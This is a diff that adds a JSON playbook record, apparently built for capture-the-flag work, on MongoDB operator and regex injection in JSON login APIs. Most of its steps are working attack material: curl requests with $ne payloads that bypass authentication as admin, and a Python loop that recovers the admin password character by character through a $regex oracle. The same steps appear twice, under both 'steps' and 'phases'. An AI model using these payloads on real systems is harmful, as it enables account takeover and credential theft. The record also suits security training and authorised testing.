@@ -1,0 +1,313 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "mongo injection",
+    "nosql auth bypass",
+    "$ne bypass"
+  ],
+  "related_techniques": [
+    "sql-injection"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Request/response showing operator injection changed the query result",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Recovered value or authenticated session",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Authentication bypassed or records leaked",
+      "Secret/flag recovered"
+    ],
+    "artifacts": [
+      "payloads",
+      "extraction log"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Operators are stringified",
+      "likely_cause": "Input cast to string before query",
+      "alternative": "Try array injection or $where via another parameter",
+      "next_technique": "sqli"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 10,
+    "max_minutes": 45,
+    "notes": "Blind regex extraction is linear in the secret length."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-nosql-injection-operators",
+  "technique_id": "TECH-1691EAFA21F677E4",
+  "name": "NoSQL injection — operator and regex injection in JSON APIs",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "nosql_injection",
+  "platform": "MongoDB-backed APIs",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "MongoDB",
+    "Node.js",
+    "Express",
+    "JSON"
+  ],
+  "description": "Inject MongoDB query operators through JSON bodies or query parameters to bypass authentication or extract data. Typical payloads use $ne, $gt, $regex, and $where; blind extraction is done with regex or time-based operators.",
+  "concept": "If user input is passed as a query object, operators like $ne change the predicate instead of being treated as a literal string.",
+  "objective": "Bypass authentication or extract records from a MongoDB-backed endpoint.",
+  "prerequisites": [],
+  "indicators": [
+    "JSON login body",
+    "MongoDB error strings or ObjectId fields",
+    "Parameters reflected into query filters",
+    "Content-Type application/json"
+  ],
+  "flag_method": {
+    "method": "Log in as admin or read the secret record, then retrieve the flag.",
+    "location": "Admin session or the users collection.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "JSON bodies preserve object types; form encoding needs bracket syntax.",
+    "$regex gives a clean boolean oracle for blind extraction.",
+    "Always test both scalar and array positions."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.699735+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "login accepts JSON",
+      "array/object accepted where scalar expected",
+      "Mongo error leaked"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "detect",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Detect query-object handling",
+      "action": "Send an object or array where a string is expected and watch for errors or behavior changes.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}'",
+      "commands": [
+        {
+          "shell": "curl -s -i 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}'",
+          "description": "",
+          "expected": "200 with a session or a different error than a wrong password."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "200 with a session or a different error than a wrong password.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try form-encoded `username[$ne]=x` if the parser expands brackets.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bypass",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Bypass authentication",
+      "action": "Use $ne/$gt/$regex to make the predicate true for the admin record.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":\"admin\",\"password\":{\"$ne\":\"x\"}}'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":\"admin\",\"password\":{\"$ne\":\"x\"}}'",
+          "description": "",
+          "expected": "Authenticated response for admin."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Authenticated response for admin.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try $regex with a prefix: {\"$regex\":\"^a\"}.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "blind",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Extract data with regex",
+      "action": "Enumerate the secret character by character through a boolean or error oracle.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import requests, string\nurl = 'http://{target}/api/login'\nknown = ''\nfor _ in range(40):\n    for ch in string.printable:\n        body = {'username':'admin','password':{'$regex':f'^{known}{ch}'}}\n        r = requests.post(url, json=body)\n        if r.status_code == 200 or 'token' in r.text:\n            known += ch; break\nprint(known)",
+      "language": "python",
+      "tool": "",
+      "expected": "Recovered password/token or flag characters.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use $where with a sleep for timing-based extraction.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "detect",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Detect query-object handling",
+      "action": "Send an object or array where a string is expected and watch for errors or behavior changes.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}'",
+      "commands": [
+        {
+          "shell": "curl -s -i 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}}'",
+          "description": "",
+          "expected": "200 with a session or a different error than a wrong password."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "200 with a session or a different error than a wrong password.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try form-encoded `username[$ne]=x` if the parser expands brackets.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "bypass",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Bypass authentication",
+      "action": "Use $ne/$gt/$regex to make the predicate true for the admin record.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":\"admin\",\"password\":{\"$ne\":\"x\"}}'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST 'http://{target}/api/login' -H 'Content-Type: application/json' -d '{\"username\":\"admin\",\"password\":{\"$ne\":\"x\"}}'",
+          "description": "",
+          "expected": "Authenticated response for admin."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Authenticated response for admin.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try $regex with a prefix: {\"$regex\":\"^a\"}.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "blind",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Extract data with regex",
+      "action": "Enumerate the secret character by character through a boolean or error oracle.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import requests, string\nurl = 'http://{target}/api/login'\nknown = ''\nfor _ in range(40):\n    for ch in string.printable:\n        body = {'username':'admin','password':{'$regex':f'^{known}{ch}'}}\n        r = requests.post(url, json=body)\n        if r.status_code == 200 or 'token' in r.text:\n            known += ch; break\nprint(known)",
+      "language": "python",
+      "tool": "",
+      "expected": "Recovered password/token or flag characters.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use $where with a sleep for timing-based extraction.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "Burp Suite",
+    "jq",
+    "python3"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:34:30.700038+00:00",
+  "updated_at": "2026-12-02T07:34:30.700049+00:00"
+}
